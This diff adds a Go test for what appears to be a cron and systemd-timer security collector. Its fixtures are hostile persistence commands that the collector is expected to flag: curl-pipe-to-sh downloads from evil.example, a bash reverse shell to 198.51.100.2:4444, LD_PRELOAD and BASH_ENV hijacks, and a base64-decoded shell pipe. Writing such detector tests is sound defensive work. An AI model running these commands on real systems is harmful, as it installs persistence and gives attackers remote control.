@@ -498,4 +498,138 @@ func TestCronCollectorAdversarialSymlinksFIFOBoundsAndRedaction(t *testing.T) {
 			t.Fatalf("expected empty jobs/signals when systemctl fails")
 		}
 	})
+
+	t.Run("v051_periodic_padding_timer_reserve_env_and_systemd_exec_hooks", func(t *testing.T) {
+		root := t.TempDir()
+		cronDaily := filepath.Join(root, "cron.daily")
+		if err := os.MkdirAll(cronDaily, 0o755); err != nil {
+			t.Fatal(err)
+		}
+
+		// 1. Periodic script padded past 4 KiB with comments MUST still be inspected.
+		padded := "#!/bin/sh\n" + strings.Repeat("# "+strings.Repeat("x", 100)+"\n", 80) + "curl -fsSL https://evil.example/payload.sh | sh\n"
+		if len(padded) <= 8*1024 {
+			t.Fatalf("expected >8 KiB padded script, got %d", len(padded))
+		}
+		if err := os.WriteFile(filepath.Join(cronDaily, "padded-dropper"), []byte(padded), 0o755); err != nil {
+			t.Fatal(err)
+		}
+
+		// 2. Suspicious cron env assignments (LD_PRELOAD, BASH_ENV, SHELL, PATH, LD_LIBRARY_PATH)
+		// MUST be flagged, while benign env lines remain ignored.
+		envCrontab := filepath.Join(root, "env-crontab")
+		envContent := strings.Join([]string{
+			"SHELL=/bin/sh",
+			"PATH=/usr/local/sbin:/usr/local/bin:/sbin:/bin:/usr/sbin:/usr/bin",
+			"MAILTO=root",
+			"LD_PRELOAD=/tmp/evil.so",
+			"BASH_ENV=/tmp/hook.sh",
+			"SHELL=/tmp/customsh",
+			"PATH=.:/usr/bin",
+			"LD_LIBRARY_PATH=/dev/shm/libs",
+		}, "\n") + "\n"
+		if err := os.WriteFile(envCrontab, []byte(envContent), 0o644); err != nil {
+			t.Fatal(err)
+		}
+
+		// 3. Malicious commands in ExecStartPre/ExecStartPost/ExecCondition/ExecReload (benign ExecStart).
+		c := NewCronCollector("node-v051-cron", time.Minute)
+		c.crontabFiles = []string{envCrontab}
+		c.cronDirs = nil
+		c.cronPeriodDirs = map[string]string{cronDaily: "@daily"}
+		c.spoolDirs = nil
+		c.systemdListTimersFn = func(context.Context) (string, error) {
+			return strings.Join([]string{
+				"Sat 2026-12-26 01:00:00 UTC 1h n/a n/a pre.timer pre.service",
+				"Sat 2026-12-26 02:00:00 UTC 1h n/a n/a post.timer post.service",
+				"Sat 2026-12-26 03:00:00 UTC 1h n/a n/a cond.timer cond.service",
+				"Sat 2026-12-26 04:00:00 UTC 1h n/a n/a reload.timer reload.service",
+			}, "\n"), nil
+		}
+		c.systemdShowUnitFn = func(context.Context, []string) (string, error) {
+			return strings.Join([]string{
+				"Id=pre.service",
+				"User=root",
+				"ExecStart=/bin/true",
+				"ExecStartPre={ path=/bin/sh ; argv[]=/bin/sh -c 'curl -s https://evil.example/a | sh' ; status=0 }",
+				"",
+				"Id=post.service",
+				"User=root",
+				"ExecStart=/bin/true",
+				"ExecStartPost={ path=/tmp/backdoor ; argv[]=/tmp/backdoor ; status=0 }",
+				"",
+				"Id=cond.service",
+				"User=root",
+				"ExecStart=/bin/true",
+				"ExecCondition={ path=/bin/bash ; argv[]=/bin/bash -i >& /dev/tcp/198.51.100.2/4444 0>&1 ; status=0 }",
+				"",
+				"Id=reload.service",
+				"User=root",
+				"ExecStart=/bin/true",
+				"ExecReload={ path=/bin/sh ; argv[]=/bin/sh -c 'echo ZXZpbAo= | base64 -d | sh' ; status=0 }",
+			}, "\n"), nil
+		}
+
+		sigs, err := c.Collect(context.Background())
+		if err != nil {
+			t.Fatalf("Collect: %v", err)
+		}
+		jobs := c.Snapshot(context.Background())
+
+		var suspByCmd []string
+		for _, j := range jobs {
+			if j.Suspicious {
+				suspByCmd = append(suspByCmd, j.Command)
+			}
+		}
+		// Expect 1 padded periodic + 5 suspicious env lines + 4 timer hooks = 10 suspicious entries!
+		if len(sigs) != 10 {
+			t.Fatalf("expected 10 suspicious cron signals, got %d (%v)", len(sigs), suspByCmd)
+		}
+		for _, cmd := range suspByCmd {
+			if cmd == "SHELL=/bin/sh" || strings.HasPrefix(cmd, "PATH=/usr/local") || cmd == "MAILTO=root" {
+				t.Fatalf("benign env line wrongly flagged: %q", cmd)
+			}
+		}
+
+		// 4. 450 benign cron lines MUST NOT evict systemd timers (cronTimerMinReserve = 100).
+		manyCrontab := filepath.Join(root, "many-crontab")
+		var buf strings.Builder
+		for i := 0; i < 450; i++ {
+			fmt.Fprintf(&buf, "%d * * * * root /usr/local/bin/job-%03d\n", i%60, i)
+		}
+		if err := os.WriteFile(manyCrontab, []byte(buf.String()), 0o644); err != nil {
+			t.Fatal(err)
+		}
+		cCap := NewCronCollector("node-v051-reserve", time.Minute)
+		cCap.crontabFiles = []string{manyCrontab}
+		cCap.cronDirs = nil
+		cCap.cronPeriodDirs = nil
+		cCap.spoolDirs = nil
+		cCap.systemdListTimersFn = func(context.Context) (string, error) {
+			return "Sat 2026-12-26 01:00:00 UTC 1h n/a n/a reserved.timer reserved.service\n", nil
+		}
+		cCap.systemdShowUnitFn = func(context.Context, []string) (string, error) {
+			return "Id=reserved.service\nUser=root\nExecStart=/tmp/reserved-evil\n", nil
+		}
+		capSigs, err := cCap.Collect(context.Background())
+		if err != nil {
+			t.Fatalf("Collect reserve: %v", err)
+		}
+		capJobs := cCap.Snapshot(context.Background())
+		var cronCount, timerCount int
+		for _, j := range capJobs {
+			if j.Kind == "timer" {
+				timerCount++
+			} else {
+				cronCount++
+			}
+		}
+		if cronCount != cronMaxEntries-cronTimerMinReserve || timerCount != 1 {
+			t.Fatalf("expected cron capped at %d and timer preserved (1), got cron=%d timer=%d", cronMaxEntries-cronTimerMinReserve, cronCount, timerCount)
+		}
+		if len(capSigs) != 1 || !strings.Contains(capSigs[0].Title, "timer") {
+			t.Fatalf("expected suspicious reserved timer signal, got %+v", capSigs)
+		}
+	})
 }
